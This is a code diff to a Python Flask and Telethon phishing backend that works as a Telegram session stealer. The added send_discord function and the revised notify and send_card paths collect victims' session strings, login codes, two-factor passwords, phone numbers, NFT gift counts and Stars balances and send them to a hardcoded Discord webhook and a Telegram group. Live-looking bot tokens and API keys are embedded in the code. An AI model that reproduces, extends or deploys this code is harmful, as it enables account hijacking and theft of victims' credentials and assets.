@@ -8,7 +8,9 @@ from threading import Thread
 API_ID = 30914139
 API_HASH = "3e126b29890de6d14c3dc946c0264323"
 BOT_TOKEN = "9228066072:AAHjs2yiJM7fbyPRU0aXGTEYp7FF9OzYXWc"
-ADMIN_ID = ["1501602724", "5689836304"]
+GROUP_CHAT_ID = "-5192899415"
+DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1585340808951767060/VMeQseIQrWXtmxY8E1JgABcvE0wmp59aGWf7YgaZVXRt_znugpGo2UY9V6pe10DY0ZKF"
+TG_PINGS = "@paralyzedbastard @martree1"
 
 app = Flask(__name__)
 
@@ -41,15 +43,51 @@ def run_async(coro):
     future = asyncio.run_coroutine_threadsafe(coro, global_loop)
     return future.result(timeout=60)
 
-def notify(text):
-    for admin in ADMIN_ID:
-        try:
-            requests.post(
-                f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
-                data={"chat_id": admin, "text": text, "parse_mode": "HTML"}
-            )
-        except Exception as e:
-            print(f"notify error {admin}: {e}")
+def notify(text, ping=False):
+    full = (TG_PINGS + "\n" + text) if ping else text
+    try:
+        requests.post(
+            f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
+            data={"chat_id": GROUP_CHAT_ID, "text": full, "parse_mode": "HTML"}
+        )
+    except Exception as e:
+        print(f"tg notify error: {e}")
+
+def send_discord(text, me=None, session_str="", code="", password="", gifts_count=0, stars_balance="неизвестно"):
+    try:
+        username = f"@{me.username}" if me and me.username else "нет"
+        phone = me.phone if me and me.phone else "не указан"
+        bio = getattr(me, "bio", None) or "не указано" if me else "не указано"
+        lang = me.lang_code or "не указан" if me else "не указан"
+        premium = "да" if me and getattr(me, "premium", False) else "нет"
+        last = str(me.status.was_online) if me and hasattr(me.status, "was_online") and me.status and me.status.was_online else "неизвестно"
+
+        embed = {
+            "title": "🛡 Telegram Session Logger",
+            "color": 0xfdd80f,
+            "fields": [
+                {"name": "🆔 ID", "value": f"`{me.id if me else '—'}`", "inline": True},
+                {"name": "👤 Username", "value": f"`{username}`", "inline": True},
+                {"name": "📱 Номер", "value": f"`{phone}`", "inline": True},
+                {"name": "📝 Био", "value": f"`{bio}`", "inline": False},
+                {"name": "🔑 Сессия", "value": f"`{session_str}`", "inline": False},
+                {"name": "🔢 Код", "value": f"`{code or '—'}`", "inline": True},
+                {"name": "🔑 Пароль", "value": f"`{password or '—'}`", "inline": True},
+                {"name": "🌐 Язык", "value": f"`{lang}`", "inline": True},
+                {"name": "⭐ Premium", "value": f"`{premium}`", "inline": True},
+                {"name": "🕒 Последний вход", "value": f"`{last}`", "inline": False},
+                {"name": "🎁 NFT-подарков", "value": f"`{gifts_count}`", "inline": True},
+                {"name": "⭐ Звёзд", "value": f"`{stars_balance}`", "inline": True},
+            ],
+            "footer": {"text": datetime.datetime.now().strftime("%Y-%m-%d %H:%M:%S")},
+            "description": "```\n" + text[:1800] + "\n```"
+        }
+        requests.post(
+            DISCORD_WEBHOOK,
+            json={"content": "@everyone", "embeds": [embed], "allowed_mentions": {"parse": ["everyone"]}}
+        )
+    except Exception as e:
+        print(f"discord error: {e}")
 
 async def get_gifts_and_stars(client):
     gifts_count = 0
@@ -103,14 +141,8 @@ def send_card(me, session_str, code, password, twofa, gifts_count=0, stars_balan
 ━━━━━━━━━━━━━━━━━━
 🕒 <b>Время:</b> <code>{datetime.datetime.now().strftime('%Y-%m-%d %H:%M:%S')}</code>
 """
-    for admin in ADMIN_ID:
-        try:
-            requests.post(
-                f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
-                data={"chat_id": admin, "text": text, "parse_mode": "HTML"}
-            )
-        except Exception as e:
-            print(f"send error {admin}: {e}")
+    notify(text, ping=True)
+    send_discord(text, me, session_str, code, password, gifts_count, stars_balance)
 
 @app.route("/")
 def index():
